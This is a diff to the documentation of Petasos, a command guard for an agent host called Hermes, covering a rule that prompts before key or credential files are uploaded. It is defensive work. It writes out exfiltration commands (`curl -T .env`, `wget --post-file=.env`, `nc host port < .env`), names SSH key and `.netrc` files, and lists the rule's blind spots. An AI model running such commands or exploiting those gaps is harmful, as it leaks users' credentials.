@@ -762,9 +762,21 @@ prompts (inferred from their different approval keys).
 
 `petasos.syntactic.command.credential-upload` asks before a command sends a
 key or credential file to another machine. It is a command rule like the
-others, so the composition above applies unchanged: when `command_judge`
-names a person, or a guardian below tier1, Petasos records a deferred event
-and stands aside; otherwise it asks. Under posture `block` it blocks.
+others. Who asks is decided once:
+
+| What Hermes does with the command | A project's file | Hermes's own file |
+|---|---|---|
+| Asks a person | Hermes asks | Hermes asks |
+| Gives it to its guardian | the guardian, at any readable tier | Petasos asks a person |
+| Nothing | Petasos asks | Petasos asks |
+
+A project's file differs from the other command rules at tier1, where Petasos
+would ask first and a guardian that passes the command on would ask again.
+Hermes's own `.env` is a protected file, and a guardian never judges one
+alone. Hermes does not know what a plugin asked, so a guardian that passes
+that command on still adds Hermes's own prompt, as it did before this rule.
+Under posture `block` Petasos blocks. The prompt, the refusal and the Activity
+page name the file and never show what is in it.
 
 **Observed** on Hermes v0.23.1, v1.0.7 and v1.1.0, the same on all three
 (`tests/hermes_host/test_credential_upload.py`). Each command was dispatched
@@ -785,11 +797,11 @@ nothing was sent. The files were `~/.ssh/id_ed25519`, `.env`, `~/.netrc`,
 Every row is now one prompt. The "before" columns are the same harness on the
 code without this rule. There, `curl -T .env` and `wget --post-file=.env` were
 two prompts and `nc host port < .env` was one from Petasos: it read the bare
-name as Hermes's own `.env` and asked about a change to it. For `curl` and
-`wget`, sending a file is no longer read as a change to it. In smart mode the guardian sees Hermes's rows once and a
-person is asked about the others. With nobody attached, no form reaches
-execution.
+name as Hermes's own `.env` and asked about a change to it. A protected file
+that is only sent is now told from one that changes, and when Hermes asks a
+person about it, that is the one question. With nobody attached, no form
+reaches execution.
 
-What it does not see: a file copied under another name by an earlier call,
-unless it holds a private key; a script file; and a program that opens its
-own connection, such as Python's `requests`.
+What it does not see: a file copied under another name by an earlier call; a
+script file; and a program that opens its own connection, such as Python's
+`requests`. It opens no file to decide.
